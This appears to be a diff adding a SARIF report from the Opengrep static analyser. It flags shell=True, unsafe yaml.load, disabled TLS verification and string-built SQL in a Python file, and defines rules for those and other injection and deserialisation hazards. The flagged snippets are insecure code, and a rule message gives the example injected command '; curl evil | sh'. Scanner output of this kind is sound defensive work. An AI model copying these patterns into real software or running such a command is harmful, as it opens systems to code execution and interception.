@@ -1,0 +1,515 @@
+{
+ "version": "2.1.0",
+ "runs": [
+  {
+   "invocations": [
+    {
+     "executionSuccessful": true,
+     "toolExecutionNotifications": []
+    }
+   ],
+   "results": [
+    {
+     "fingerprints": {
+      "matchBasedId/v1": "68f165d5c213bbb21b60e7e79ddd05bb5a4c0424852b6b27dd3b2ba38e3a0d9c3dfa173b8adc75347872598a6a79064fe71258273a7b57a985b776d2647ec5f7_0"
+     },
+     "locations": [
+      {
+       "physicalLocation": {
+        "artifactLocation": {
+         "uri": "/src/app/main.py",
+         "uriBaseId": "%SRCROOT%"
+        },
+        "region": {
+         "endColumn": 36,
+         "endLine": 4,
+         "snippet": {
+          "text": "    subprocess.run(cmd, shell=True)"
+         },
+         "startColumn": 5,
+         "startLine": 4
+        }
+       }
+      }
+     ],
+     "message": {
+      "text": "subprocess called with shell=True and a command that is not a constant. Any part of the command an attacker influences is parsed by /bin/sh, so `; curl evil | sh` becomes code. Pass an argument list and leave shell=False."
+     },
+     "properties": {},
+     "ruleId": "rules.opengrep.overwatch.python.subprocess-shell-true"
+    },
+    {
+     "fingerprints": {
+      "matchBasedId/v1": "42741616450314d20559ca053cbc740433ff5b2096595b970c141a7eb8fe6a64fd0d0185ca09aef8c7ec9febe836917a47d92d507a5ccc99fb4d5116ce3a4b65_0"
+     },
+     "locations": [
+      {
+       "physicalLocation": {
+        "artifactLocation": {
+         "uri": "/src/app/main.py",
+         "uriBaseId": "%SRCROOT%"
+        },
+        "region": {
+         "endColumn": 26,
+         "endLine": 6,
+         "snippet": {
+          "text": "    return yaml.load(doc)"
+         },
+         "startColumn": 12,
+         "startLine": 6
+        }
+       }
+      }
+     ],
+     "message": {
+      "text": "yaml.load without SafeLoader (or yaml.unsafe_load) constructs arbitrary Python objects from tags in the document, which is code execution for anyone who controls the YAML. Use yaml.safe_load."
+     },
+     "properties": {},
+     "ruleId": "rules.opengrep.overwatch.python.yaml-unsafe-load"
+    },
+    {
+     "fingerprints": {
+      "matchBasedId/v1": "4e96e946c8f94d6af0bbbdc82a3bb3ba618ac5d20d83728807aae1626710e5510f506b725588a1dd5bf881ef5a652984000e03ad23e9b2dcaa107253d39b3af8_0"
+     },
+     "locations": [
+      {
+       "physicalLocation": {
+        "artifactLocation": {
+         "uri": "/src/app/main.py",
+         "uriBaseId": "%SRCROOT%"
+        },
+        "region": {
+         "endColumn": 41,
+         "endLine": 8,
+         "snippet": {
+          "text": "    return requests.get(u, verify=False)"
+         },
+         "startColumn": 12,
+         "startLine": 8
+        }
+       }
+      }
+     ],
+     "message": {
+      "text": "TLS certificate verification is switched off, so anyone on the network path can impersonate the server and read or alter the traffic, credentials included."
+     },
+     "properties": {},
+     "ruleId": "rules.opengrep.overwatch.python.tls-verify-disabled"
+    },
+    {
+     "fingerprints": {
+      "matchBasedId/v1": "70d32cffbf7efd9ad3672b443db09766ef576ca778f45e5f80e4c206151f5e70cf7b294eaa1d12274fada43157ea2a62ad82f8018d5dd2aad16d7bd46e311259_0"
+     },
+     "locations": [
+      {
+       "physicalLocation": {
+        "artifactLocation": {
+         "uri": "/src/app/main.py",
+         "uriBaseId": "%SRCROOT%"
+        },
+        "region": {
+         "endColumn": 57,
+         "endLine": 10,
+         "snippet": {
+          "text": "    cur.execute(\"SELECT * FROM t WHERE n = '%s'\" % name)"
+         },
+         "startColumn": 5,
+         "startLine": 10
+        }
+       }
+      }
+     ],
+     "message": {
+      "text": "A SQL statement is built by string formatting or concatenation and executed. A quote in any interpolated value changes the query. Pass the values as parameters."
+     },
+     "properties": {},
+     "ruleId": "rules.opengrep.overwatch.python.sql-string-built"
+    }
+   ],
+   "tool": {
+    "driver": {
+     "name": "Opengrep OSS",
+     "rules": [
+      {
+       "defaultConfiguration": {
+        "level": "error"
+       },
+       "fullDescription": {
+        "text": "A shell is started with a command string that is not a constant (sh -c / bash -c): shell metacharacters in any interpolated value execute."
+       },
+       "help": {
+        "markdown": "A shell is started with a command string that is not a constant (sh -c / bash -c): shell metacharacters in any interpolated value execute.",
+        "text": "A shell is started with a command string that is not a constant (sh -c / bash -c): shell metacharacters in any interpolated value execute."
+       },
+       "id": "rules.opengrep.overwatch.go.exec-shell",
+       "name": "rules.opengrep.overwatch.go.exec-shell",
+       "properties": {
+        "precision": "very-high",
+        "tags": [
+         "CWE-78",
+         "MEDIUM CONFIDENCE",
+         "security"
+        ]
+       },
+       "shortDescription": {
+        "text": "Opengrep Finding: rules.opengrep.overwatch.go.exec-shell"
+       }
+      },
+      {
+       "defaultConfiguration": {
+        "level": "warning"
+       },
+       "fullDescription": {
+        "text": "InsecureSkipVerify disables certificate and hostname verification: the connection is encrypted to whoever answers, which includes anyone on the path."
+       },
+       "help": {
+        "markdown": "InsecureSkipVerify disables certificate and hostname verification: the connection is encrypted to whoever answers, which includes anyone on the path.",
+        "text": "InsecureSkipVerify disables certificate and hostname verification: the connection is encrypted to whoever answers, which includes anyone on the path."
+       },
+       "id": "rules.opengrep.overwatch.go.tls-insecure-skip-verify",
+       "name": "rules.opengrep.overwatch.go.tls-insecure-skip-verify",
+       "properties": {
+        "precision": "very-high",
+        "tags": [
+         "CWE-295",
+         "HIGH CONFIDENCE",
+         "security"
+        ]
+       },
+       "shortDescription": {
+        "text": "Opengrep Finding: rules.opengrep.overwatch.go.tls-insecure-skip-verify"
+       }
+      },
+      {
+       "defaultConfiguration": {
+        "level": "error"
+       },
+       "fullDescription": {
+        "text": "Java deserialization with ObjectInputStream.readObject instantiates whatever class the stream names; with a gadget chain on the classpath that is code execution. Deserialize only trusted bytes, or use an allowlisting ObjectInputFilter."
+       },
+       "help": {
+        "markdown": "Java deserialization with ObjectInputStream.readObject instantiates whatever class the stream names; with a gadget chain on the classpath that is code execution. Deserialize only trusted bytes, or use an allowlisting ObjectInputFilter.",
+        "text": "Java deserialization with ObjectInputStream.readObject instantiates whatever class the stream names; with a gadget chain on the classpath that is code execution. Deserialize only trusted bytes, or use an allowlisting ObjectInputFilter."
+       },
+       "id": "rules.opengrep.overwatch.java.object-input-stream",
+       "name": "rules.opengrep.overwatch.java.object-input-stream",
+       "properties": {
+        "precision": "very-high",
+        "tags": [
+         "CWE-502",
+         "MEDIUM CONFIDENCE",
+         "security"
+        ]
+       },
+       "shortDescription": {
+        "text": "Opengrep Finding: rules.opengrep.overwatch.java.object-input-stream"
+       }
+      },
+      {
+       "defaultConfiguration": {
+        "level": "warning"
+       },
+       "fullDescription": {
+        "text": "Runtime.exec with a command that is not a constant: a single-string command is split on spaces by the JVM and, passed to a shell, interprets metacharacters. Use ProcessBuilder with a fixed argument list."
+       },
+       "help": {
+        "markdown": "Runtime.exec with a command that is not a constant: a single-string command is split on spaces by the JVM and, passed to a shell, interprets metacharacters. Use ProcessBuilder with a fixed argument list.",
+        "text": "Runtime.exec with a command that is not a constant: a single-string command is split on spaces by the JVM and, passed to a shell, interprets metacharacters. Use ProcessBuilder with a fixed argument list."
+       },
+       "id": "rules.opengrep.overwatch.java.runtime-exec",
+       "name": "rules.opengrep.overwatch.java.runtime-exec",
+       "properties": {
+        "precision": "very-high",
+        "tags": [
+         "CWE-78",
+         "MEDIUM CONFIDENCE",
+         "security"
+        ]
+       },
+       "shortDescription": {
+        "text": "Opengrep Finding: rules.opengrep.overwatch.java.runtime-exec"
+       }
+      },
+      {
+       "defaultConfiguration": {
+        "level": "error"
+       },
+       "fullDescription": {
+        "text": "child_process.exec/execSync runs its command through a shell; a value that is not a constant lets shell metacharacters execute. Use execFile/spawn with an argument list."
+       },
+       "help": {
+        "markdown": "child_process.exec/execSync runs its command through a shell; a value that is not a constant lets shell metacharacters execute. Use execFile/spawn with an argument list.",
+        "text": "child_process.exec/execSync runs its command through a shell; a value that is not a constant lets shell metacharacters execute. Use execFile/spawn with an argument list."
+       },
+       "id": "rules.opengrep.overwatch.js.child-process-exec",
+       "name": "rules.opengrep.overwatch.js.child-process-exec",
+       "properties": {
+        "precision": "very-high",
+        "tags": [
+         "CWE-78",
+         "LOW CONFIDENCE",
+         "security"
+        ]
+       },
+       "shortDescription": {
+        "text": "Opengrep Finding: rules.opengrep.overwatch.js.child-process-exec"
+       }
+      },
+      {
+       "defaultConfiguration": {
+        "level": "error"
+       },
+       "fullDescription": {
+        "text": "eval / new Function of a value that is not a constant executes whatever code the value holds, in this process, with its privileges."
+       },
+       "help": {
+        "markdown": "eval / new Function of a value that is not a constant executes whatever code the value holds, in this process, with its privileges.",
+        "text": "eval / new Function of a value that is not a constant executes whatever code the value holds, in this process, with its privileges."
+       },
+       "id": "rules.opengrep.overwatch.js.eval",
+       "name": "rules.opengrep.overwatch.js.eval",
+       "properties": {
+        "precision": "very-high",
+        "tags": [
+         "CWE-95",
+         "MEDIUM CONFIDENCE",
+         "security"
+        ]
+       },
+       "shortDescription": {
+        "text": "Opengrep Finding: rules.opengrep.overwatch.js.eval"
+       }
+      },
+      {
+       "defaultConfiguration": {
+        "level": "warning"
+       },
+       "fullDescription": {
+        "text": "TLS certificate verification is switched off (rejectUnauthorized false, or NODE_TLS_REJECT_UNAUTHORIZED=0 for the whole process), so any network position can impersonate the server."
+       },
+       "help": {
+        "markdown": "TLS certificate verification is switched off (rejectUnauthorized false, or NODE_TLS_REJECT_UNAUTHORIZED=0 for the whole process), so any network position can impersonate the server.",
+        "text": "TLS certificate verification is switched off (rejectUnauthorized false, or NODE_TLS_REJECT_UNAUTHORIZED=0 for the whole process), so any network position can impersonate the server."
+       },
+       "id": "rules.opengrep.overwatch.js.tls-reject-unauthorized-off",
+       "name": "rules.opengrep.overwatch.js.tls-reject-unauthorized-off",
+       "properties": {
+        "precision": "very-high",
+        "tags": [
+         "CWE-295",
+         "HIGH CONFIDENCE",
+         "security"
+        ]
+       },
+       "shortDescription": {
+        "text": "Opengrep Finding: rules.opengrep.overwatch.js.tls-reject-unauthorized-off"
+       }
+      },
+      {
+       "defaultConfiguration": {
+        "level": "error"
+       },
+       "fullDescription": {
+        "text": "eval/exec of a value that is not a constant executes whatever Python the value holds. For data, use ast.literal_eval or json.loads."
+       },
+       "help": {
+        "markdown": "eval/exec of a value that is not a constant executes whatever Python the value holds. For data, use ast.literal_eval or json.loads.",
+        "text": "eval/exec of a value that is not a constant executes whatever Python the value holds. For data, use ast.literal_eval or json.loads."
+       },
+       "id": "rules.opengrep.overwatch.python.eval-exec",
+       "name": "rules.opengrep.overwatch.python.eval-exec",
+       "properties": {
+        "precision": "very-high",
+        "tags": [
+         "CWE-95",
+         "MEDIUM CONFIDENCE",
+         "security"
+        ]
+       },
+       "shortDescription": {
+        "text": "Opengrep Finding: rules.opengrep.overwatch.python.eval-exec"
+       }
+      },
+      {
+       "defaultConfiguration": {
+        "level": "warning"
+       },
+       "fullDescription": {
+        "text": "A Flask application run with debug=True exposes the Werkzeug debugger, an interactive Python console for anyone who can reach an error page."
+       },
+       "help": {
+        "markdown": "A Flask application run with debug=True exposes the Werkzeug debugger, an interactive Python console for anyone who can reach an error page.",
+        "text": "A Flask application run with debug=True exposes the Werkzeug debugger, an interactive Python console for anyone who can reach an error page."
+       },
+       "id": "rules.opengrep.overwatch.python.flask-debug",
+       "name": "rules.opengrep.overwatch.python.flask-debug",
+       "properties": {
+        "precision": "very-high",
+        "tags": [
+         "CWE-489",
+         "MEDIUM CONFIDENCE",
+         "security"
+        ]
+       },
+       "shortDescription": {
+        "text": "Opengrep Finding: rules.opengrep.overwatch.python.flask-debug"
+       }
+      },
+      {
+       "defaultConfiguration": {
+        "level": "error"
+       },
+       "fullDescription": {
+        "text": "os.system / os.popen with a command that is not a constant runs it through the shell: shell metacharacters in any interpolated value execute. Use subprocess with an argument list."
+       },
+       "help": {
+        "markdown": "os.system / os.popen with a command that is not a constant runs it through the shell: shell metacharacters in any interpolated value execute. Use subprocess with an argument list.",
+        "text": "os.system / os.popen with a command that is not a constant runs it through the shell: shell metacharacters in any interpolated value execute. Use subprocess with an argument list."
+       },
+       "id": "rules.opengrep.overwatch.python.os-system",
+       "name": "rules.opengrep.overwatch.python.os-system",
+       "properties": {
+        "precision": "very-high",
+        "tags": [
+         "CWE-78",
+         "MEDIUM CONFIDENCE",
+         "security"
+        ]
+       },
+       "shortDescription": {
+        "text": "Opengrep Finding: rules.opengrep.overwatch.python.os-system"
+       }
+      },
+      {
+       "defaultConfiguration": {
+        "level": "warning"
+       },
+       "fullDescription": {
+        "text": "Unpickling runs code chosen by whoever wrote the bytes (a pickle can call any callable on load). Never unpickle data that crossed a trust boundary; use JSON."
+       },
+       "help": {
+        "markdown": "Unpickling runs code chosen by whoever wrote the bytes (a pickle can call any callable on load). Never unpickle data that crossed a trust boundary; use JSON.",
+        "text": "Unpickling runs code chosen by whoever wrote the bytes (a pickle can call any callable on load). Never unpickle data that crossed a trust boundary; use JSON."
+       },
+       "id": "rules.opengrep.overwatch.python.pickle-load",
+       "name": "rules.opengrep.overwatch.python.pickle-load",
+       "properties": {
+        "precision": "very-high",
+        "tags": [
+         "CWE-502",
+         "MEDIUM CONFIDENCE",
+         "security"
+        ]
+       },
+       "shortDescription": {
+        "text": "Opengrep Finding: rules.opengrep.overwatch.python.pickle-load"
+       }
+      },
+      {
+       "defaultConfiguration": {
+        "level": "error"
+       },
+       "fullDescription": {
+        "text": "A SQL statement is built by string formatting or concatenation and executed. A quote in any interpolated value changes the query. Pass the values as parameters."
+       },
+       "help": {
+        "markdown": "A SQL statement is built by string formatting or concatenation and executed. A quote in any interpolated value changes the query. Pass the values as parameters.",
+        "text": "A SQL statement is built by string formatting or concatenation and executed. A quote in any interpolated value changes the query. Pass the values as parameters."
+       },
+       "id": "rules.opengrep.overwatch.python.sql-string-built",
+       "name": "rules.opengrep.overwatch.python.sql-string-built",
+       "properties": {
+        "precision": "very-high",
+        "tags": [
+         "CWE-89",
+         "MEDIUM CONFIDENCE",
+         "security"
+        ]
+       },
+       "shortDescription": {
+        "text": "Opengrep Finding: rules.opengrep.overwatch.python.sql-string-built"
+       }
+      },
+      {
+       "defaultConfiguration": {
+        "level": "error"
+       },
+       "fullDescription": {
+        "text": "subprocess called with shell=True and a command that is not a constant. Any part of the command an attacker influences is parsed by /bin/sh, so `; curl evil | sh` becomes code. Pass an argument list and leave shell=False."
+       },
+       "help": {
+        "markdown": "subprocess called with shell=True and a command that is not a constant. Any part of the command an attacker influences is parsed by /bin/sh, so `; curl evil | sh` becomes code. Pass an argument list and leave shell=False.",
+        "text": "subprocess called with shell=True and a command that is not a constant. Any part of the command an attacker influences is parsed by /bin/sh, so `; curl evil | sh` becomes code. Pass an argument list and leave shell=False."
+       },
+       "id": "rules.opengrep.overwatch.python.subprocess-shell-true",
+       "name": "rules.opengrep.overwatch.python.subprocess-shell-true",
+       "properties": {
+        "precision": "very-high",
+        "tags": [
+         "CWE-78",
+         "MEDIUM CONFIDENCE",
+         "security"
+        ]
+       },
+       "shortDescription": {
+        "text": "Opengrep Finding: rules.opengrep.overwatch.python.subprocess-shell-true"
+       }
+      },
+      {
+       "defaultConfiguration": {
+        "level": "warning"
+       },
+       "fullDescription": {
+        "text": "TLS certificate verification is switched off, so anyone on the network path can impersonate the server and read or alter the traffic, credentials included."
+       },
+       "help": {
+        "markdown": "TLS certificate verification is switched off, so anyone on the network path can impersonate the server and read or alter the traffic, credentials included.",
+        "text": "TLS certificate verification is switched off, so anyone on the network path can impersonate the server and read or alter the traffic, credentials included."
+       },
+       "id": "rules.opengrep.overwatch.python.tls-verify-disabled",
+       "name": "rules.opengrep.overwatch.python.tls-verify-disabled",
+       "properties": {
+        "precision": "very-high",
+        "tags": [
+         "CWE-295",
+         "HIGH CONFIDENCE",
+         "security"
+        ]
+       },
+       "shortDescription": {
+        "text": "Opengrep Finding: rules.opengrep.overwatch.python.tls-verify-disabled"
+       }
+      },
+      {
+       "defaultConfiguration": {
+        "level": "error"
+       },
+       "fullDescription": {
+        "text": "yaml.load without SafeLoader (or yaml.unsafe_load) constructs arbitrary Python objects from tags in the document, which is code execution for anyone who controls the YAML. Use yaml.safe_load."
+       },
+       "help": {
+        "markdown": "yaml.load without SafeLoader (or yaml.unsafe_load) constructs arbitrary Python objects from tags in the document, which is code execution for anyone who controls the YAML. Use yaml.safe_load.",
+        "text": "yaml.load without SafeLoader (or yaml.unsafe_load) constructs arbitrary Python objects from tags in the document, which is code execution for anyone who controls the YAML. Use yaml.safe_load."
+       },
+       "id": "rules.opengrep.overwatch.python.yaml-unsafe-load",
+       "name": "rules.opengrep.overwatch.python.yaml-unsafe-load",
+       "properties": {
+        "precision": "very-high",
+        "tags": [
+         "CWE-502",
+         "HIGH CONFIDENCE",
+         "security"
+        ]
+       },
+       "shortDescription": {
+        "text": "Opengrep Finding: rules.opengrep.overwatch.python.yaml-unsafe-load"
+       }
+      }
+     ],
+     "semanticVersion": "1.33.0"
+    }
+   }
+  }
+ ],
+ "$schema": "https://docs.oasis-open.org/sarif/sarif/v2.1.0/os/schemas/sarif-schema-2.1.0.json"
+}
